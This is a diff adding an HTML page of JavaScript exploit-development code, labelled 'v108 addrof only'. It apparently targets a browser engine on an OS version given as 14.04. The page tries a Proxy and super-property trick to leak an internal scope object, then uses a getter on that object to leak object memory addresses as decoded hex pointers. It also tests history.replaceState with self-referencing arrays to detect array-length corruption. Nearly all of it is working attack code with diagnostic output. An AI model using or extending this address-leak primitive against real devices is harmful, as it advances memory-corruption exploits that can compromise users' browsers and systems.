@@ -1,0 +1,262 @@
+<!DOCTYPE html>
+<html><head><title>v108 addrof only</title>
+<style>body{background:#000;color:#0f0;font:11px monospace;white-space:pre-wrap;word-break:break-all}</style>
+</head><body>
+<div id="out"></div>
+<script>
+var o = document.getElementById('out');
+var l = '';
+function p(s) { l += s + '\n'; o.textContent = l; }
+p('BUILD:v108 wobkot addrof test (lightweight)');
+
+// ========================================================
+// T1: Super-call + Proxy scope leak
+// ========================================================
+p('');
+p('=== T1: scope object extraction ===');
+var scope = null;
+(function() {
+  try {
+    class Leaker {
+      leak() {
+        return super.foo;
+      }
+    }
+
+    Leaker.prototype.__proto__ = new Proxy(
+      {},
+      {
+        get: function(target, propertyName, receiver) {
+          return receiver;
+        },
+      },
+    );
+
+    var leak = Leaker.prototype.leak;
+    p('T1a: extracted leak method');
+
+    var receiver = leak();
+    p('T1b: receiver type = ' + typeof receiver);
+
+    if (typeof receiver === 'undefined') {
+      p('T1b: receiver is undefined — Proxy returned undefined this');
+      p('T1b: trying leak.call(undefined)...');
+      receiver = leak.call(undefined);
+      p('T1b2: type = ' + typeof receiver);
+    }
+
+    if (receiver !== undefined && receiver !== null) {
+      p('T1c: receiver = ' + String(receiver).substring(0, 80));
+
+      if (typeof receiver === 'function') {
+        p('T1c: receiver is a function! calling it...');
+        scope = receiver();
+        p('T1c: scope type = ' + typeof scope);
+        p('T1c: scope = ' + String(scope).substring(0, 80));
+      } else {
+        scope = receiver;
+        p('T1c: using receiver directly as scope');
+      }
+
+      if (scope !== null && scope !== undefined) {
+        p('T1d: scope type = ' + typeof scope);
+        try {
+          p('T1d: scope constructor = ' + (scope.constructor ? scope.constructor.name : 'none'));
+        } catch(e) {}
+        try {
+          var keys = Object.keys(scope);
+          p('T1d: scope keys = ' + keys.length + ': ' + keys.slice(0, 5).join(','));
+        } catch(e) { p('T1d: keys err: ' + e.message.substring(0,40)); }
+        try {
+          var ownProps = Object.getOwnPropertyNames(scope);
+          p('T1d: scope ownProps = ' + ownProps.length + ': ' + ownProps.slice(0, 10).join(','));
+        } catch(e) { p('T1d: ownProps err: ' + e.message.substring(0,40)); }
+      }
+    } else {
+      p('T1b: scope extraction FAILED — receiver is ' + receiver);
+    }
+  } catch(e) {
+    p('T1 err: ' + e.message.substring(0,80));
+    p('T1 stack: ' + (e.stack || '').substring(0,300));
+  }
+})();
+
+// ========================================================
+// T2: If we have scope, try the full addrof leak
+// ========================================================
+p('');
+p('=== T2: addrof via scope getter ===');
+(function() {
+  if (!scope) {
+    p('T2: SKIP — no scope from T1');
+    return;
+  }
+
+  try {
+    var testObj = {marker: 0xCAFEBABE};
+    var testAB = new ArrayBuffer(64);
+    var testArr = [1.1, 2.2, 3.3];
+
+    // Create getter function with indexed properties
+    var getter = function() {};
+    for (var i = 0; i < 0x10000; i++) {
+      getter[i] = i;
+    }
+    getter[0] = testObj;
+    getter[1] = testAB;
+    getter[2] = testArr;
+
+    Object.defineProperty(scope, 'a', { get: getter, configurable: true });
+    p('T2a: getter defined on scope');
+
+    var leakResult = scope.a;
+    p('T2b: scope.a type = ' + typeof leakResult);
+
+    if (typeof leakResult === 'symbol') {
+      p('T2c: IT IS A SYMBOL! extracting pointer bytes...');
+      var leakSymbol = Object(leakResult);
+      var leakStr = leakSymbol.toString().slice(7);
+      // Remove trailing )
+      if (leakStr.charAt(leakStr.length - 1) === ')') {
+        leakStr = leakStr.slice(0, -1);
+      }
+      p('T2c: description length = ' + leakStr.length + ' chars');
+
+      var view = new DataView(new ArrayBuffer(8));
+
+      for (var idx = 0; idx < 3; idx++) {
+        for (var j = 0; j < 4; j++) {
+          var c = leakStr.charCodeAt(idx * 4 + j);
+          view.setUint8(j * 2, c & 0xff);
+          view.setUint8(j * 2 + 1, c >> 8);
+        }
+        var lo = view.getUint32(0, true);
+        var hi = view.getUint32(4, true);
+        var hex = '0x' + ('00000000' + hi.toString(16)).slice(-8) + ('00000000' + lo.toString(16)).slice(-8);
+        p('T2d: obj[' + idx + '] addr = ' + hex);
+      }
+      p('');
+      p('****** ADDROF WORKS ON 14.04 !! ******');
+    } else if (typeof leakResult === 'string') {
+      p('T2c: got string: "' + leakResult.substring(0, 80) + '"');
+      p('T2c: length = ' + leakResult.length);
+      // Maybe the pointer bytes are in the string?
+      if (leakResult.length >= 4) {
+        for (var idx = 0; idx < Math.min(3, Math.floor(leakResult.length / 4)); idx++) {
+          var view = new DataView(new ArrayBuffer(8));
+          for (var j = 0; j < 4; j++) {
+            var c = leakResult.charCodeAt(idx * 4 + j);
+            view.setUint8(j * 2, c & 0xff);
+            view.setUint8(j * 2 + 1, c >> 8);
+          }
+          var lo = view.getUint32(0, true);
+          var hi = view.getUint32(4, true);
+          p('T2d: bytes[' + idx + '] = 0x' + ('00000000' + hi.toString(16)).slice(-8) + ('00000000' + lo.toString(16)).slice(-8));
+        }
+      }
+    } else if (typeof leakResult === 'object') {
+      p('T2c: got object: ' + String(leakResult).substring(0, 80));
+      p('T2c: constructor: ' + (leakResult && leakResult.constructor ? leakResult.constructor.name : 'none'));
+    } else if (typeof leakResult === 'number') {
+      p('T2c: got number: ' + leakResult);
+      var view = new DataView(new ArrayBuffer(8));
+      view.setFloat64(0, leakResult, true);
+      p('T2c: as hex: 0x' + ('00000000' + view.getUint32(4, true).toString(16)).slice(-8) + ('00000000' + view.getUint32(0, true).toString(16)).slice(-8));
+    } else {
+      p('T2c: unexpected type: ' + typeof leakResult + ' = ' + String(leakResult).substring(0, 80));
+    }
+  } catch(e) {
+    p('T2 err: ' + e.message.substring(0,80));
+    p('T2 stack: ' + (e.stack || '').substring(0,300));
+  }
+})();
+
+// ========================================================
+// T3: Multiple calling patterns for scope extraction
+// ========================================================
+p('');
+p('=== T3: calling patterns ===');
+(function() {
+  try {
+    class L2 {
+      leak() { return super.foo; }
+    }
+    L2.prototype.__proto__ = new Proxy({}, {
+      get: function(t, p, r) { return r; }
+    });
+    var lk = L2.prototype.leak;
+
+    var patterns = [
+      ['leak()', function() { return lk(); }],
+      ['leak.call(undefined)', function() { return lk.call(undefined); }],
+      ['leak.call(null)', function() { return lk.call(null); }],
+      ['leak.call({})', function() { return lk.call({}); }],
+      ['leak.call(window)', function() { return lk.call(window); }],
+      ['Reflect.apply(leak,undef,[])', function() { return Reflect.apply(lk, undefined, []); }],
+      ['leak.bind(undefined)()', function() { return lk.bind(undefined)(); }],
+      ['new Proxy(leak,{})()', function() { return new Proxy(lk, {apply:function(t,th,a){return t.call(th);}})(); }],
+    ];
+
+    for (var i = 0; i < patterns.length; i++) {
+      try {
+        var r = patterns[i][1]();
+        p('T3: ' + patterns[i][0] + ' -> ' + typeof r + ': ' + String(r).substring(0, 50));
+      } catch(e) {
+        p('T3: ' + patterns[i][0] + ' -> ERR: ' + e.message.substring(0, 50));
+      }
+    }
+  } catch(e) {
+    p('T3 err: ' + e.message.substring(0,80));
+  }
+})();
+
+// ========================================================
+// T4: history.replaceState basic viability (no large allocs)
+// ========================================================
+p('');
+p('=== T4: history.replaceState basics ===');
+(function() {
+  try {
+    // Test 1: basic
+    history.replaceState({x: 1}, '');
+    p('T4a: replaceState works, state.x = ' + history.state.x);
+
+    // Test 2: circular array — does it corrupt length?
+    var a = new Array(100);
+    for (var i = 0; i < 100; i++) a[i] = i;
+    a[50] = a; // self-reference
+    history.replaceState(a, '');
+    var s = history.state;
+    p('T4b: circular array len = ' + s.length + ' (expect 100 or corrupted)');
+    p('T4b: s[50] is array: ' + Array.isArray(s[50]));
+    p('T4b: s[50] === s: ' + (s[50] === s));
+
+    // Test 3: nested self-reference with specific pattern
+    var b = new Array(256);
+    b[0] = [1];
+    b[1] = {};
+    b[2] = b; // self-ref
+    b[255] = -64000;
+    history.replaceState(b, '');
+    var s2 = history.state;
+    p('T4c: nested self-ref len = ' + s2.length + ' (256 = no corruption, other = corruption!)');
+
+    // Test 4: bigger array
+    var c = new Array(0x1000); // 4096
+    c[0] = [1];
+    c[1] = {};
+    c[2] = c;
+    c[c.length - 6] = -64000;
+    history.replaceState(c, '');
+    var s3 = history.state;
+    p('T4d: 4096 self-ref len = ' + s3.length + ' (4096 = no corruption, 0x5001=' + 0x5001 + ' = corruption!)');
+
+    history.replaceState(null, '');
+  } catch(e) {
+    p('T4 err: ' + e.message.substring(0,80));
+  }
+})();
+
+p('');
+p('=== ALL DONE ===');
+</script></body></html>
